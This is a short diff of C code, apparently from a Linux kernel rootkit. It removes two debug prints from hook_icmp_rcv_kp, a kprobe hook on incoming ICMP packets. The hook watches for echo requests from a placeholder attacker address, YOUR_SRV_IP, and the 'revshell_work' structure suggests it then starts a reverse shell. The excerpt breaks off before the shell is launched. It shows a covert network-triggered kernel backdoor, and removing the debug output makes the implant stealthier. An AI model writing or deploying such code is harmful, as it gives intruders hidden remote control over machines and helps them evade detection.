@@ -384,13 +384,11 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
     u32 trigger_ip;
     struct revshell_work *rw;
 
-    pr_err("NCH_DBG: kp fired skb=%px\n", skb);
     if (!skb) return 0;
     iph = ip_hdr(skb);
     if (!iph || iph->protocol != IPPROTO_ICMP) return 0;
     icmph = icmp_hdr(skb);
     if (!icmph) return 0;
-    pr_err("NCH_DBG: saddr=%pI4 type=%u seq=%u\n", &iph->saddr, icmph->type, ntohs(icmph->un.echo.sequence));
     if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL)) return 0;
     if (iph->saddr == trigger_ip &&
         icmph->type == ICMP_ECHO &&
